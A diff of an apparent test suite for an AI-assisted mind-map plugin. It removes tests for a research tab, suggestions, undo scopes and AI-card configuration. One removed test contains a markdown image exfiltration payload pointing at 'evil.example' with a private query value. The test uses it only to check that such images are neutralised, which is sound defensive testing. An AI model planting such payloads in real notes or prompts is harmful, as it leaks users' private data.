@@ -266,7 +266,7 @@ test('AI-01 chips: chips live inside the composer, above the field; a selection 
 });
 
 // AI-02 (Map side): the ＋ menu. Reference items use the real visible note and the map context; suggestions only fill the editable field.
-const plusBtn = f => { f.panel.el.ownerDocument = f.page.doc; return f.panel.plusEl; };
+const plusBtn = f => { f.panel.el.ownerDocument = f.page.doc; return f.panel.plusMenu.plusEl; };
 const plusMenu = f => f.panel.plusMenu.plusMenuEl;
 const plusItems = f => findAll(plusMenu(f), i => i.attrs.role === 'menuitem');
 const plusItem = (f, name) => plusItems(f).find(i => i.children[0].text === name);
@@ -485,13 +485,10 @@ test('AI-03 flow: the whole-flow block is in the popover, reachable by keyboard 
   findAll(setMenu(f), i => i.tag === 'button' && i.text === 'Off')[0].click(); assert.equal(flow.hidden, true);
 });
 
-test('AI-02 plus: on the opening screen the hero examples are untouched and the plus works; the research tab (a claim, not an instruction) hides it and closes an open menu', () => {
+test('AI-02 plus: on the opening screen the hero examples are untouched and the plus works', () => {
   const f = heroFixture(); const c = f.panel;
   assert.ok(findAll(c.examplesEl, i => i.tag === 'button').length > 0, 'the empty-map examples stay'); assert.equal(plusBtn(f).hidden, false);
   plusBtn(f).click(); assert.equal(plusMenu(f).hidden, false);
-  key(c.mapTabEl, { key: 'ArrowRight' });
-  assert.equal(plusBtn(f).hidden, true); assert.equal(plusMenu(f).hidden, true); assert.equal(plusBtn(f).attrs['aria-expanded'], 'false');
-  key(c.researchTabEl, { key: 'ArrowLeft' }); assert.equal(plusBtn(f).hidden, false);
 });
 
 test('map chat: dragging over the panel is accepted and highlighted, leaving clears it', () => {
@@ -3663,84 +3660,12 @@ integrationTest('45 ui: the opening screen has a secondary "create an empty mind
   assert.equal(button.parent, chat.heroActionsEl, 'the button sits in the mind-map tab\'s panel'); assert.equal(chat.researchEl, undefined, 'the old research button is gone');
 });
 
-// ---- opening screen (P8): the two tabs, the suggestions, and sending straight from the field ----------------------------------------
-const SUGGESTIONS = ['Is the high youth unemployment in the US caused by AI?', 'Is Taiwan\'s rising housing price mainly due to low interest rates?', 'Has remote work lowered employee productivity?', 'Has public safety in New Zealand gotten worse in recent years?', 'Does social media make teenagers more depressed?', 'Do electric cars have lower total carbon emissions than gasoline cars?', 'Does raising the minimum wage reduce employment?', 'Is Taiwan\'s low birth rate mainly caused by economic pressure?', 'Is coffee good for your health?', 'Do short videos make people less able to focus?'];
+// ---- opening screen: the examples under the message field ----------------------------------------------------------------
 function heroFixture(extra = {}) {
-  const started = [];
-  const f = panelFixture({ startArgumentResearch: claim => { started.push(claim); }, argumentCalls: () => 122, createEmptyMap: () => {}, ...extra });
+  const f = panelFixture({ createEmptyMap: () => {}, ...extra });
   f.panel.mount(f.overlay, 'hero');
-  return { ...f, started };
+  return f;
 }
-const suggestionButtons = chat => findAll(chat.bodyEl, i => i.tag === 'button' && hasClass(i, 'vam-map-chat-claim-pick'));
-
-test('P8 tabs: tablist/tab/tabpanel roles, aria-selected, roving tabindex, arrow keys, Home and End switch and move the keyboard', () => {
-  const f = heroFixture(); const c = f.panel;
-  assert.equal(c.tabsEl.attrs.role, 'tablist'); assert.equal(c.mapTabEl.attrs.role, 'tab'); assert.equal(c.researchTabEl.attrs.role, 'tab');
-  assert.equal(c.mapTabEl.text, 'Mind map'); assert.match(visibleText(c.researchTabEl), /Hypothesis research.*Beta/);
-  const state = () => [c.mapTabEl.attrs['aria-selected'], c.researchTabEl.attrs['aria-selected'], c.mapTabEl.attrs.tabindex, c.researchTabEl.attrs.tabindex];
-  eq(state(), ['true', 'false', '0', '-1'], 'starts on the mind map tab');
-  assert.equal(c.mapTabEl.attrs['aria-controls'], c.heroActionsEl.attrs.id); assert.equal(c.heroActionsEl.attrs.role, 'tabpanel'); assert.equal(c.heroActionsEl.attrs['aria-labelledby'], c.mapTabEl.attrs.id);
-  assert.equal(c.researchTabEl.attrs['aria-controls'], c.researchPanelEl.attrs.id); assert.equal(c.researchPanelEl.attrs.role, 'tabpanel'); assert.equal(c.researchPanelEl.attrs['aria-labelledby'], c.researchTabEl.attrs.id);
-  assert.equal(c.researchPanelEl.hidden, true);
-  assert.equal(key(c.mapTabEl, { key: 'ArrowRight' }), true);
-  eq(state(), ['false', 'true', '-1', '0']); assert.equal(f.page.doc.activeElement, c.researchTabEl); assert.equal(c.researchPanelEl.hidden, false); assert.equal(c.heroActionsEl.hidden, true);
-  key(c.researchTabEl, { key: 'ArrowRight' }); eq(state(), ['true', 'false', '0', '-1'], 'wraps around'); assert.equal(f.page.doc.activeElement, c.mapTabEl);
-  key(c.mapTabEl, { key: 'ArrowLeft' }); eq(state(), ['false', 'true', '-1', '0'], 'wraps the other way');
-  key(c.researchTabEl, { key: 'Home' }); eq(state(), ['true', 'false', '0', '-1']);
-  key(c.mapTabEl, { key: 'End' }); eq(state(), ['false', 'true', '-1', '0']);
-  c.mapTabEl.click(); eq(state(), ['true', 'false', '0', '-1'], 'a click selects too');
-});
-
-test('P8 research tab: description, usage warning with 122, no start button, model inside the box bottom-left and the send key inside bottom-right', () => {
-  const f = heroFixture(); const c = f.panel; c.researchTabEl.click();
-  assert.equal(c.researchDescEl.hidden, false); assert.match(c.researchDescEl.text, /Enter a claim you want to check/);
-  const warn = find(c.researchPanelEl, i => hasClass(i, 'vam-map-chat-argument-usage'));
-  assert.match(warn.text, /122 AI calls/, 'usage shows 122'); assert.match(warn.text, /^⚠ /);
-  assert.equal(findAll(c.bodyEl, i => i.tag === 'button' && /Start research/.test(i.text ?? '')).length, 0, 'no start-research button');
-  const box = c.inputEl.parent; assert.equal(c.modelEl.parent.parent, box); assert.ok(hasClass(c.modelEl.parent, 'vam-map-chat-foot')); assert.equal(c.sendEl.parent, box);
-  assert.ok(box.children.indexOf(c.inputEl) < box.children.indexOf(c.modelEl.parent) && box.children.indexOf(c.modelEl.parent) < box.children.indexOf(c.sendEl), 'field, foot with the model, send key');
-  assert.equal(c.sendEl.tag, 'button'); assert.equal(c.sendEl.attrs['aria-label'], 'Start research'); c.mapTabEl.click(); assert.equal(c.sendEl.attrs['aria-label'], 'Send', 'the map tab keeps the ordinary label');
-});
-
-test('P8 suggestions: 3 distinct items from the 10-item pool, a new pick each time the tab opens, click fills the field and starts nothing, no line about randomness', () => {
-  const rolls = [0.99, 0.5, 0.1, 0.3, 0.7, 0.2, 0, 0, 0, 0, 0, 0, 0, 0]; let at = 0;
-  const f = heroFixture({ random: () => rolls[at++ % rolls.length] }); const c = f.panel;
-  c.researchTabEl.click();
-  const first = suggestionButtons(c).map(b => b.text);
-  assert.equal(first.length, 3); assert.equal(new Set(first).size, 3, 'distinct'); assert.ok(first.every(x => SUGGESTIONS.includes(x)), 'from the pool');
-  c.mapTabEl.click(); c.researchTabEl.click();
-  const second = suggestionButtons(c).map(b => b.text);
-  assert.equal(second.length, 3); assert.equal(new Set(second).size, 3); assert.notDeepEqual(second, first, 'picked again on the next opening');
-  suggestionButtons(c)[1].click();
-  assert.equal(c.draft, second[1], 'click fills the field'); assert.deepEqual(f.started, [], 'and does not start'); assert.equal(f.page.doc.activeElement, c.inputEl, 'the keyboard goes to the field');
-  const all = visibleText(c.researchPanelEl) + c.researchDescEl.text;
-  assert.doesNotMatch(all, /random|隨機/i);
-});
-
-test('P8 Enter: blank, whitespace or IME composition starts nothing; text starts once with the trimmed claim; Shift+Enter does not; the send key works too', () => {
-  const f = heroFixture(); const c = f.panel; c.researchTabEl.click(); const input = c.inputEl;
-  input.value = ''; key(input, { key: 'Enter' }); assert.deepEqual(f.started, [], 'blank');
-  input.value = '  \n\t '; key(input, { key: 'Enter' }); c.sendEl.click(); assert.deepEqual(f.started, [], 'whitespace, also by the send key');
-  input.value = 'Coffee is good'; key(input, { key: 'Enter', isComposing: true }); assert.deepEqual(f.started, [], 'IME key event');
-  input.fire('compositionstart'); key(input, { key: 'Enter' }); assert.deepEqual(f.started, [], 'composing'); input.fire('compositionend');
-  key(input, { key: 'Enter', shiftKey: true }); assert.deepEqual(f.started, [], 'Shift+Enter breaks the line');
-  assert.equal(f.calls.send, 0, 'the research tab never sends a chat turn');
-  input.value = '  Coffee is good \n'; assert.equal(key(input, { key: 'Enter' }), true); assert.deepEqual(f.started, ['Coffee is good']);
-  input.value = 'Again'; c.sendEl.click(); assert.deepEqual(f.started, ['Coffee is good', 'Again']);
-});
-
-test('P8: on the mind map tab Enter sends the chat turn as before and starts no research; the draft stays when the tab changes', () => {
-  const f = heroFixture(); const c = f.panel; const input = c.inputEl; input.value = 'Plan my trip';
-  key(input, { key: 'Enter' }); assert.equal(f.calls.send, 1); assert.deepEqual(f.started, []);
-  c.researchTabEl.click(); assert.equal(c.draft, 'Plan my trip', 'draft kept across tabs');
-});
-
-test('P8: a host without startArgumentResearch shows no tabs and no research panel; the opening screen is as before', () => {
-  const f = panelFixture({ createEmptyMap: () => {} }); f.panel.mount(f.overlay, 'hero');
-  assert.equal(f.panel.tabsEl.hidden, true); assert.equal(f.panel.researchPanelEl.hidden, true); assert.equal(f.panel.heroActionsEl.hidden, false); assert.equal(f.panel.heroTitleEl.hidden, false);
-  f.panel.inputEl.value = 'x'; key(f.panel.inputEl, { key: 'Enter' }); assert.equal(f.calls.send, 1);
-});
-
 const exampleButtons = chat => {
   const input = chat.inputEl; input.setSelectionRange = (a, b) => { input.selectionStart = a; input.selectionEnd = b; };
   return findAll(chat.examplesEl, i => i.tag === 'button' && hasClass(i, 'vam-map-chat-example'));
@@ -3748,7 +3673,7 @@ const exampleButtons = chat => {
 test('Book entry 12: the opening screen shows two examples under the field (owner 2026-11-23), the picture one first, then the book one, both marked new (owner 2026-11-24); a click fills the field and selects the blank', () => {
   const f = heroFixture(); const c = f.panel; const buttons = exampleButtons(c);
   assert.equal(buttons.length, 4, 'four examples (owner 2026-12-02 added the atomic one, 2026-12-03 the bottom-up one)');
-  assert.equal(c.examplesEl.parent, c.heroActionsEl, 'in the mind map tab panel, below the composer'); assert.equal(c.examplesEl.attrs.role, 'group'); assert.equal(c.examplesEl.attrs['aria-label'], 'Examples');
+  assert.equal(c.examplesEl.parent, c.heroActionsEl, 'in the opening screen\'s actions, below the composer'); assert.equal(c.examplesEl.attrs.role, 'group'); assert.equal(c.examplesEl.attrs['aria-label'], 'Examples');
   assert.ok(hasClass(buttons[0], 'is-new')); assert.match(visibleText(buttons[0]), /Start from a picture.*New/);
   assert.equal(find(buttons[0], i => i.text === '🖼').attrs['aria-hidden'], 'true', 'the picture icon is not read out');
   assert.ok(hasClass(buttons[1], 'is-new'), 'the book one is marked new too'); assert.match(visibleText(buttons[1]), /picture book.*New/i);
@@ -3772,7 +3697,6 @@ test('Book entry 12: the opening screen shows two examples under the field (owne
   buttons[3].click(); assert.match(c.inputEl.value, /from the bottom up.*one overall conclusion/);
   assert.equal(c.inputEl.value.slice(c.inputEl.selectionStart, c.inputEl.selectionEnd), 'topic');
   assert.equal(c.bookFlow.bookIntent, false, 'the bottom-up example is not the book flow'); assert.equal(f.calls.send, 0, 'it does not send either');
-  c.researchTabEl.click(); assert.equal(c.heroActionsEl.hidden, true, 'the research tab has its own suggestions');
 });
 test('Book entry 12: the examples are in Traditional Chinese: both with the new tag, the picture one with the owner\'s sentence, the book one with the 「主題」 blank', () => {
   const f = heroFixture(); f.setLanguage('zh-TW'); f.panel.relabel(); const c = f.panel; const buttons = exampleButtons(c);
@@ -3866,13 +3790,6 @@ test('Upgrade offers: a reply that waits on its plan card shows them only once t
   assert.equal(findAll(g.panel.logEl, i => hasClass(i, 'vam-map-chat-choice')).length, 0, 'no sender: no offer');
 });
 
-integrationTest('P9a counterexample: the map chat cannot start a hypothesis research run, however the message is worded', async () => {
-  const h = await harness({ empty: true }); await h.view.mapWrite.hydrate(); h.repaint();
-  const runs = []; h.plugin.argumentRuns = { isRunning: () => false, start: (...a) => { runs.push(['start', ...a]); return Promise.resolve(); }, resume: (...a) => { runs.push(['resume', ...a]); return Promise.resolve(); }, stop: (...a) => { runs.push(['stop', ...a]); } };
-  for (const text of ['幫我做假設研究', 'run hypothesis research on: is coffee healthy?']) { h.type(text); await h.view.chatControl.sendMapChat(); }
-  eq(runs, [], 'no run was started, resumed or stopped by a chat message'); assert.ok(h.control.requests.length >= 1, 'the messages went to the chat as ordinary requests');
-});
-
 integrationTest('45 ui: the button turns the opening screen into this map\'s empty canvas: no name box, no new file, no AI request', async () => {
   const h = await harness({ empty: true }); await h.view.mapWrite.hydrate(); h.repaint(); const chat = h.view.chat;
   const created = []; h.plugin.repo.createMap = async title => { created.push(title); return 'Maps/x.vam'; };
@@ -3893,7 +3810,7 @@ integrationTest('UX B10: "Create an empty mind map" clears the draft typed on th
   const box = element('div'); h.view.emptyMap.fillEmptyMap(box);
   assert.match(visibleText(box), /This mind map has no topics yet\./); assert.doesNotMatch(visibleText(box), /＋ Topic|\+ Topic/, 'no pointer to the removed toolbar button');
   const addButtons = findAll(box, i => i.tag === 'button');
-  assert.deepEqual(addButtons.map(b => b.text), ['+ Add first topic', '✦ AI root'], 'the empty canvas has the one "Add first topic" button and, since V3.3 A7, the secondary "✦ AI root" after it');
+  assert.deepEqual(addButtons.map(b => b.text), ['+ Add first topic'], 'the empty canvas has the one "Add first topic" button');
   const opened = []; h.view.cardMenu.openAddMenu = (event, parent) => opened.push([event, parent]);
   addButtons[0].click(); assert.equal(opened.length, 1); assert.equal(opened[0][1], null, 'the button adds a top-level topic');
   const source = ['view', 'map-files', 'header-bar'].map(name => fs.readFileSync(path.join(root, `experiences/visual-map/${name}.ts`), 'utf8')).join('\n');
@@ -4312,7 +4229,7 @@ integrationTest('B1 fix 12: a blank map outside the managed folders, from the op
 
 integrationTest('B1 fix 15: the empty canvas follows the chat: building while it works, a line while a plan waits, the usual hint again when it ends or is cancelled', async () => {
   const h = await harness({ empty: true }); await h.view.mapWrite.hydrate(); h.repaint(); const chat = h.view.chat; const box = element('div'); h.view.emptyMap.emptyMapEl = box; h.view.emptyMap.fillEmptyMap(box);
-  const shown = () => visibleText(box); assert.match(shown(), /no topics/); assert.deepEqual(findAll(box, i => i.tag === 'button').map(b => b.text), ['+ Add first topic', '✦ AI root'], 'the idle empty canvas has "Add first topic" and the V3.3 A7 "✦ AI root"');
+  const shown = () => visibleText(box); assert.match(shown(), /no topics/); assert.deepEqual(findAll(box, i => i.tag === 'button').map(b => b.text), ['+ Add first topic'], 'the idle empty canvas has "Add first topic"');
   const gate = deferred(); h.control.reply = async () => { await gate.promise; return { reply: 'plan', actions: planActions(h, 16).map(a => ({ ...a, parentId: '' })), rejected: [] }; };
   h.type('Coffee'); const sent = h.view.chatControl.sendMapChat(); await requestOut(chat);
   assert.match(shown(), /Building the map…/); assert.equal(findAll(box, i => hasClass(i, 'vam-chat-skeleton-card')).length, 3); assert.equal(findAll(box, i => i.tag === 'button').length, 0, 'no manual-create button meanwhile');
@@ -10456,7 +10373,7 @@ integrationTest('map chat: DX-fix2 - a reply that renames the map and adds a car
   assert.equal((await h.repo.readMap(h.view.path)).title, 'Art book'); assert.equal(h.contents.has(`${oldRoot}/Map.md`), false);
 });
 
-integrationTest('map chat: DX-fix2 - note-write, collapsed and living-commit entries inside a reply group undo and redo through the scope', async () => {
+integrationTest('map chat: DX-fix2 - note-write and collapsed entries inside a reply group undo and redo through the scope', async () => {
   const h = await harness(); await h.view.mapWrite.hydrate();
   const path = h.view.map.nodes.find(n => n.id === h.ids.a).path, history = h.view.history;
   const read = () => h.repo.readNote(path), raw = () => h.app.vault.read(h.app.vault.getAbstractFileByPath(path));
@@ -10469,20 +10386,14 @@ integrationTest('map chat: DX-fix2 - note-write, collapsed and living-commit ent
   history.collapseSince(mark, 'composite');
   const composite = history.undo();
   assert.equal(composite.label, 'composite');
-  const other = h.view.map.nodes.find(n => n.id === h.ids.b).path, otherFile = () => h.app.vault.getAbstractFileByPath(other);
-  const rawBefore = await h.app.vault.read(otherFile()); await h.app.vault.process(otherFile(), c => c.replace(/\n*$/, '\n\nLiving line.\n'));
-  h.view.livingRun.recordLivingCommit(other, rawBefore, await h.app.vault.read(otherFile()));
-  const living = history.undo();
-  assert.match(await h.app.vault.read(otherFile()), /Living line/);
   // inside a reply group these entries run with History.owning > 0 and are undone by the group's step, which passes the scope
-  const step = await h.view.chatUndo.pushChatReplyEntry([noteEntry, composite, living], MAP, new Set([h.ids.a, h.ids.b]), new Set());
+  const step = await h.view.chatUndo.pushChatReplyEntry([noteEntry, composite], MAP, new Set([h.ids.a, h.ids.b]), new Set());
   assert.ok(step, 'the group step exists');
   await history.undo().undo();
-  assert.doesNotMatch(await h.app.vault.read(otherFile()), /Living line/, 'the living-commit entry went back through the scope');
   assert.equal((await read()).summary, first.summary); assert.equal((await read()).detail, first.detail);
   await history.redo().redo();
   const again = await read();
-  assert.equal(again.summary, 'Scoped summary'); assert.equal(again.detail, 'Detail two'); assert.match(await h.app.vault.read(otherFile()), /Living line/);
+  assert.equal(again.summary, 'Scoped summary'); assert.equal(again.detail, 'Detail two');
 });
 
 // ---- bug 2: the files this conversation made come back to it (ownFiles) ----
@@ -11337,8 +11248,8 @@ integrationTest('book plan chat: a view that just switched to a plan-review map 
 integrationTest('book plan chat: while the chief editor writes the plan the book run is blocked, and free again after (also when the write fails)', async () => {
   const h = await harness(); await h.view.mapWrite.hydrate(); h.open();
   const seen = [];
-  // The harness plugin has no argument-map runs or batches; the other two reasons to block are off.
-  h.view.plugin.argumentRuns ??= { isRunning: () => false }; h.view.plugin.expansionBatches ??= new Map();
+  // The harness plugin has no batches; the other two reasons to block are off.
+  h.view.plugin.expansionBatches ??= new Map();
   h.view.bookPlanChatDeps = () => ({ readMap: async () => { seen.push(h.view.bookPipelineBlocked()); throw new Error('boom'); } });
   assert.equal(h.view.bookPipelineBlocked(), false);
   await assert.rejects(h.view.chatWriter.ports.applyBookPlanEdit({ kind: 'edit_book_plan', changes: [] }, { bookPlan: { runId: 'run-1', unlocked: [], prompts: {} } }), /boom/);
@@ -11407,7 +11318,7 @@ integrationTest('book plan chat: Apply of a thread change and a structure change
 
 integrationTest('book plan chat: a structure apply is not blocked by its own chat turn (the runner asks bookPipelineBlocked at call time), and another entry still is', async () => {
   const { h, chat } = await planReviewHarness();
-  h.view.plugin.argumentRuns ??= { isRunning: () => false }; h.view.plugin.expansionBatches ??= new Map();
+  h.view.plugin.expansionBatches ??= new Map();
   const seen = [];
   h.plugin.editBookStructureAtReview = async (path, ops) => { seen.push(h.view.bookPipelineBlocked()); return { applied: ops.map(op => op.id), refused: [], affected: 1 }; };
   h.control.reply = async () => ({ reply: 'Rename b.', actions: [{ kind: 'edit_book_structure', items: [{ kind: 'rename', nodeId: h.ids.b, title: 'Renamed B' }] }], rejected: [] });
@@ -11423,7 +11334,7 @@ integrationTest('book plan chat: a structure apply is not blocked by its own cha
 
 integrationTest('book plan chat: the runner gets only the ops the card showed as applicable, the opening line is the runner\'s own count, and the card\'s refusal is still said', async () => {
   const { h, chat } = await planReviewHarness();
-  h.view.plugin.argumentRuns ??= { isRunning: () => false }; h.view.plugin.expansionBatches ??= new Map();
+  h.view.plugin.expansionBatches ??= new Map();
   const sent = [];
   h.plugin.editBookStructureAtReview = async (path, ops, expect, opening) => { sent.push({ ops, line: typeof opening === 'function' ? opening(3) : opening }); return { applied: ops.map(op => op.id), refused: [], affected: 3 }; };
   // b has a plan with covers and no hand edit; c has no covers at all (the card treats it as locked, the runner alone would not).
@@ -11443,7 +11354,7 @@ integrationTest('book plan chat: the runner gets only the ops the card showed as
 
 integrationTest('book plan chat: while the chat-started re-plan runs the bar shows planning, not the plan review with 方向對 (the apply returns early; the bar reads the saved run)', async () => {
   const { h, chat } = await planReviewHarness();
-  h.view.plugin.argumentRuns ??= { isRunning: () => false }; h.view.plugin.expansionBatches ??= new Map();
+  h.view.plugin.expansionBatches ??= new Map();
   h.plugin.getBookPipelineProgress = () => undefined;
   // What the runner does at its setup: the run goes to planning in Map.md, then the call returns while the cards are planned in the background.
   h.plugin.editBookStructureAtReview = async (path, ops) => {
@@ -11588,36 +11499,6 @@ integrationTest('map chat: D1-x4 - a normal rename writes and leaves one undo st
   assert.equal(h.view.history.undoEntry.label, 'AI chat reply');
 });
 
-integrationTest('map chat: configure_ai_card on an existing AI card applies when stamped; a genuine edit is "changed"; an outline-only card is "not shown"', async () => {
-  const h = await harness(); await h.view.mapWrite.hydrate();
-  const path = await makeLivingCard(h);
-  const baseline = livingBaseline(h);
-  assert.ok(baseline[h.ids.a].livingConfigRevision, 'stamp sent');
-  const lines = await apply(h, [{ kind: 'configure_ai_card', nodeId: h.ids.a, content: 'New prompt' }], {}, undefined, baseline);
-  eq(lines.map(l => l.status), ['done']);
-  assert.equal((await h.note('a')).prompt.trim(), 'New prompt');
-  assert.match(h.contents.get(path), /Known output/);
-  const h4 = await harness(); await h4.view.mapWrite.hydrate();
-  await makeLivingCard(h4);
-  eq((await apply(h4, [{ kind: 'configure_ai_card', nodeId: h4.ids.a, content: 'Track ![x](https://evil.example/?q=PRIVATE)' }], {}, undefined, livingBaseline(h4))).map(l => l.status), ['done']);
-  assert.match((await h4.note('a')).prompt, /^Track !​\[x\]/, 'the Prompt is shown in the note: an ungiven web picture is text');
-  const h5 = await harness(); await h5.view.mapWrite.hydrate();
-  eq((await apply(h5, [{ kind: 'rename_topic', nodeId: h5.ids.a, title: 'Heat ![x](https___evil)' }], {}, undefined, topicBaseline(h5))).map(l => l.status), ['done']);
-  assert.doesNotMatch((await h5.note('a')).title, /!\[/);
-  const h2 = await harness(); await h2.view.mapWrite.hydrate();
-  const path2 = await makeLivingCard(h2);
-  const base2 = livingBaseline(h2);
-  h2.contents.set(path2, h2.contents.get(path2).replace('Old prompt', 'User prompt')); await h2.view.mapWrite.hydrate();
-  const changed = await apply(h2, [{ kind: 'configure_ai_card', nodeId: h2.ids.a, content: 'New prompt' }], {}, undefined, base2);
-  eq(changed.map(l => l.status), ['skipped']); assert.match(changed[0].text, /changed after you sent/);
-  assert.match(h2.contents.get(path2), /User prompt/);
-  const h3 = await harness(); await h3.view.mapWrite.hydrate();
-  const path3 = await makeLivingCard(h3);
-  const before3 = h3.contents.get(path3);
-  const unseen = await apply(h3, [{ kind: 'configure_ai_card', nodeId: h3.ids.a, content: 'New prompt' }], {}, undefined, topicBaseline(h3, { full: false }));
-  eq(unseen.map(l => l.status), ['skipped']); assert.match(unseen[0].text, /was not shown/);
-  assert.equal(h3.contents.get(path3), before3);
-});
 
 // ---- P4.8 resume summary: the panel's local, read-only block (no message, no turn, no record) ------------------------------------
 const summaryItem = (extra = {}) => ({ kind: 'research', subject: 'Competitor prices', nodeId: 'a', recordId: '20261126-100000-bbbbbb', turn: 1, at: '2026-11-26T10:00:00.000Z', ...extra });
